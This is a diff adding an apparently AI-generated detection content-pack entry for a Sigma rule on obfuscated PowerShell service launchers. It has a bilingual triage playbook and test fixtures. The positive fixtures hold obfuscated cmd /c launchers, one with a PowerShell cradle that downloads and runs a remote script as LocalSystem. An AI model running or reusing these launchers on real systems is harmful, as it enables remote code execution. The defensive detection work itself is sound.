@@ -1,0 +1,138 @@
+{
+  "rule": {
+    "id": "4c54ba8f-73d2-4d40-8890-d9cf1dca3d30",
+    "title": "Invoke-Obfuscation VAR++ LAUNCHER OBFUSCATION - Security",
+    "level": "high",
+    "status": "test",
+    "author": "Timur Zinniatullin, oscd.community",
+    "path": "windows/builtin/security/win_security_invoke_obfuscation_via_var_services_security.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/builtin/security/win_security_invoke_obfuscation_via_var_services_security.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1027",
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se instaló un servicio (EID 4697 de Security) cuyo ServiceFileName es un lanzador cmd /c que encadena variables 'set' y marcadores de formato -f de PowerShell. Coincide con el patrón VAR++ de Invoke-Obfuscation e indica PowerShell ofuscado ejecutándose como servicio.",
+      "what_it_detects": "EventID 4697 donde ServiceFileName contiene '&&set', 'cmd', '/c' y '-f', además de al menos un marcador de formato entre {0} y {5}. El lanzador guarda el payload en variables de entorno y luego lo ejecuta con cmd /c %VAR%.",
+      "why_it_matters": "Los atacantes usan la ofuscación (T1027) para ocultar la ejecución de PowerShell (T1059.001). Instalarla como servicio suele implicar ejecución como SYSTEM, persistencia o movimiento lateral remoto mediante creación de servicios al estilo PsExec.",
+      "triage_steps": [
+        "Lea el ServiceFileName completo. Reconstruya manualmente los format strings para recuperar el comando real y busque DownloadString, IEX o URLs.",
+        "Identifique al instalador con SubjectUserName y SubjectDomainName; luego revise ServiceName y ServiceAccount. Un nombre de servicio aleatorio sugiere herramientas de ejecución remota.",
+        "Revise si la sesión de inicio fue de red (EID 4624 tipo 3) y anote la IP de origen para detectar movimiento lateral.",
+        "En el mismo host, +/- 15 minutos, busque los EID 7045/7036 de System, script blocks 4104 de PowerShell y procesos hijos de services.exe.",
+        "Consulte los logs de proxy y DNS para los dominios o IPs obtenidos del payload decodificado.",
+        "Busque el mismo patrón de ServiceFileName o el mismo SubjectUserName en otros hosts y en alertas previas."
+      ],
+      "false_positives": [
+        "La regla no indica falsos positivos conocidos; un lanzador de servicio ofuscado casi nunca es legítimo.",
+        "Ejercicios autorizados de red team o pruebas de penetración con Invoke-Obfuscation; confírmelo con el alcance acordado."
+      ],
+      "response_steps": [
+        "Confirme que el comando decodificado es malicioso o que ninguna prueba autorizada lo justifica.",
+        "Aísle el host y deshabilite o restablezca la cuenta que instaló el servicio.",
+        "Detenga y elimine el servicio malicioso después de preservar el evento, la clave de registro del servicio y los artefactos de memoria o de triage.",
+        "Bloquee las URLs e IPs recuperadas y busque el mismo patrón en todo el entorno.",
+        "Rote las credenciales expuestas en el host; al terminar el alcance, reinstale o restaure el equipo."
+      ],
+      "severity_rationale": "El nivel alto es adecuado porque un PowerShell fuertemente ofuscado instalado como servicio rara vez es benigno y suele implicar ejecución de código con privilegios."
+    },
+    "en": {
+      "summary": "A service was installed (Security EID 4697) whose ServiceFileName is a cmd /c launcher that chains 'set' variables and PowerShell -f format-string placeholders. This matches the Invoke-Obfuscation VAR++ launcher pattern and points to obfuscated PowerShell running as a service.",
+      "what_it_detects": "EventID 4697 where ServiceFileName contains '&&set', 'cmd', '/c' and '-f', plus at least one format placeholder from {0} to {5}. The launcher stores the payload in environment variables and then runs it through cmd /c %VAR%.",
+      "why_it_matters": "Attackers use obfuscation (T1027) to hide PowerShell execution (T1059.001) from defenders. Installing it as a service usually means SYSTEM-level execution, persistence or remote lateral movement tools such as PsExec-style service creation.",
+      "triage_steps": [
+        "Read the full ServiceFileName. Rebuild the format strings by hand to recover the real command, and look for DownloadString, IEX or URLs.",
+        "Identify the installer from SubjectUserName and SubjectDomainName, then ServiceName and ServiceAccount. Random service names point to remote execution tooling.",
+        "Check whether the logon session came over the network (EID 4624 type 3) and note the source IP so you can find lateral movement.",
+        "On the same host within +/- 15 minutes, look for System EID 7045/7036, PowerShell 4104 script blocks, and process creation under services.exe.",
+        "Check proxy and DNS logs for any domains or IPs recovered from the decoded payload.",
+        "Look for the same ServiceFileName pattern or SubjectUserName on other hosts and in earlier alerts."
+      ],
+      "false_positives": [
+        "The rule lists none as known. Obfuscated service launchers are very unlikely to be legitimate.",
+        "Authorized red team or penetration tests that use Invoke-Obfuscation. Confirm with the engagement scope."
+      ],
+      "response_steps": [
+        "Confirm the decoded command is malicious, or that no authorized test explains it.",
+        "Isolate the host and disable or reset the account that installed the service.",
+        "Stop and delete the malicious service after collecting the event, the service registry key and memory or triage artifacts.",
+        "Block the recovered URLs and IPs. Hunt for the same pattern across the estate.",
+        "Rotate credentials that were exposed on the host, then reimage or restore it once scoping is finished."
+      ],
+      "severity_rationale": "High fits because heavily obfuscated PowerShell installed as a service rarely has a benign cause and usually means privileged code execution."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Service installed with a VAR++ obfuscated cmd /c launcher that uses set variables and -f format placeholders",
+        "event": {
+          "EventID": 4697,
+          "Computer": "WS-0142.andes.example.com",
+          "SubjectUserName": "jperez",
+          "SubjectDomainName": "ANDES",
+          "ServiceName": "xKqLmTzv",
+          "ServiceFileName": "CMD /C\"sET KUR=Invoke-Expression (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1')&&Set MxI=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe .( \\\"{2}{1}{0}\\\" -f 'pt','EscRi','INvOk' ).Invoke( ( .( \\\"{0}{1}\\\" -f'D','IR' ) ( \\\"{0}{1}\\\"-f'ENV:kU','R')).\\\"vAlUe\\\" )&& CMD /C%mXI%\"",
+          "ServiceType": "0x10",
+          "ServiceStartType": "3",
+          "ServiceAccount": "LocalSystem"
+        }
+      },
+      {
+        "description": "Lowercase cmd.exe path variant with the {3} placeholder",
+        "event": {
+          "EventID": 4697,
+          "Computer": "SRV-FILE-02.andes.example.com",
+          "SubjectUserName": "svc_backup",
+          "SubjectDomainName": "ANDES",
+          "ServiceName": "pQwErTy",
+          "ServiceFileName": "c:\\windows\\system32\\cmd.exe /c \"set DeJLz=Invoke-Expression (New-Object Net.WebClient).DownloadString&&set yBKM=powershell -noex (\\\"{2}{3}{0}{1}\\\"-f 'e','NT','e','NViRONM') && c:\\windows\\system32\\cmd.exe /c %ybkm%\"",
+          "ServiceType": "0x10",
+          "ServiceStartType": "3",
+          "ServiceAccount": "LocalSystem"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate service installation pointing to a normal executable",
+        "event": {
+          "EventID": 4697,
+          "Computer": "WS-0142.andes.example.com",
+          "SubjectUserName": "WS-0142$",
+          "SubjectDomainName": "ANDES",
+          "ServiceName": "ExampleUpdateSvc",
+          "ServiceFileName": "\"C:\\Program Files\\Example\\Updater\\updater.exe\" -service",
+          "ServiceType": "0x10",
+          "ServiceStartType": "2",
+          "ServiceAccount": "LocalSystem"
+        }
+      },
+      {
+        "description": "cmd /c wrapper with a spaced '&& set' and no format placeholders, so '&&set' and {n} do not match",
+        "event": {
+          "EventID": 4697,
+          "Computer": "SRV-APP-01.andes.example.com",
+          "SubjectUserName": "admin_mrojas",
+          "SubjectDomainName": "ANDES",
+          "ServiceName": "AppAgent",
+          "ServiceFileName": "cmd.exe /c cd /d C:\\Apps\\Agent && set AGENT_MODE=service && agent.exe -f config.ini",
+          "ServiceType": "0x10",
+          "ServiceStartType": "2",
+          "ServiceAccount": "LocalSystem"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
